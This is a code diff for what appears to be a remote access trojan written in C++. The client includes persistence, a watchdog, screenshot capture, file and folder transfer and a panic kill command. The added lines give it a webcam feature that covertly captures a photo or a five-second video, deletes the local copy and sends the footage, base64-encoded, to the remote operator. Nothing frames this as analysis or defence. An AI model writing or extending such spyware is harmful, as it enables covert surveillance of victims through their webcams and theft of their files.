@@ -8,6 +8,7 @@
 #include "screenshot.h"
 #include "file_transfer.h"
 #include "folder_transfer.h"
+#include "webcam.h"
 #include "persist.h"
 #include "watchdog.h"
 #include "logger.h"
@@ -146,6 +147,21 @@ int main(int argc, char** argv) {
                         net.send_frame("{\"type\":\"result\",\"output\":\"panic executed\"}");
                         Sleep(200);
                         ExitProcess(0);
+                    } else if (mode == "webcam_photo" || mode == "webcam_video") {
+                        WebcamResult wr = (mode == "webcam_photo") ? capture_webcam_photo() : capture_webcam_video(5);
+                        if (!wr.ok) {
+                            out = "webcam failed: " + wr.error;
+                        } else {
+                            auto b64 = download_file_b64(wr.path);
+                            DeleteFileA(wr.path.c_str());
+                            if (b64.empty()) out = "webcam send failed";
+                            else {
+                                std::string ext = (mode == "webcam_photo") ? ".jpg" : ".mp4";
+                                std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"webcam_" + agent_id + ext + "\",\"output\":\"" + mode + "\"}";
+                                net.send_frame(resp);
+                                continue;
+                            }
+                        }
                     } else if (mode == "screenshot") {
                         auto b64 = capture_screenshot_b64();
                         std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"shot_" + agent_id + ".bmp\",\"output\":\"screenshot\"}";
